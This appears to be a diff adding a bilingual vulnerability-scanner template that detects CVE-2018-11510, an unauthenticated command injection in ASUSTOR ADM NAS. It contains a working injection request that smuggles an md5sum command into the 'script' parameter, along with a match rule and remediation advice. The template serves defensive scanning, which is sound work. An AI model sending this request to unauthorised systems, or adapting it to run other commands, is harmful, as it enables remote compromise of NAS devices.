@@ -1,0 +1,53 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv4-asustor-aggregatejs-rce
+CVEId: "CVE-2018-11510"
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: "/portal/apis/aggrecate_js.cgi?script=launcher%22%26echo%20-n%20%27zzza123456%27|md5sum|cut%20-d%20%27%20%27%20-f1%26%22"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "script 参数闭合命令拼接，执行 md5sum 固定串"
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: "a6c7f3663fe821e897c453945f3da784"
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 88
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: '9.8'
+Fingerprint: ''
+Lang: [php]
+Tags: [rce]
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: "ASUSTOR ADM aggrecate_js.cgi 远程命令执行"
+    Description: |
+      华芸 ASUSTOR ADM NAS 系统 /portal/apis/aggrecate_js.cgi 的 script 参数未过滤，通过 %22 闭合双引号后拼接系统命令（CVE-2018-11510），未授权即可命令执行。
+      判定依据：命令对固定字符串 zzza123456 计算 md5sum，响应回显固定哈希 a6c7f3663fe821e897c453945f3da784；该值不可能出现在正常页面，命中即证明命令被执行。
+    Solution: |
+      升级 ADM 固件；对 script 参数做白名单校验；限制该接口的外网暴露。
+  en:
+    Name: "ASUSTOR ADM aggrecate_js.cgi Remote Command Execution"
+    Description: |
+      The script parameter of /portal/apis/aggrecate_js.cgi in ASUSTOR ADM NAS is unsanitized; closing the double quote (%22) allows command concatenation (CVE-2018-11510) without authentication.
+      Detection: the injected command computes md5sum of the fixed string zzza123456 and the response echoes the constant hash a6c7f3663fe821e897c453945f3da784, which cannot appear in normal pages — a hit proves command execution.
+    Solution: |
+      Upgrade ADM firmware; whitelist the script parameter; restrict external exposure.
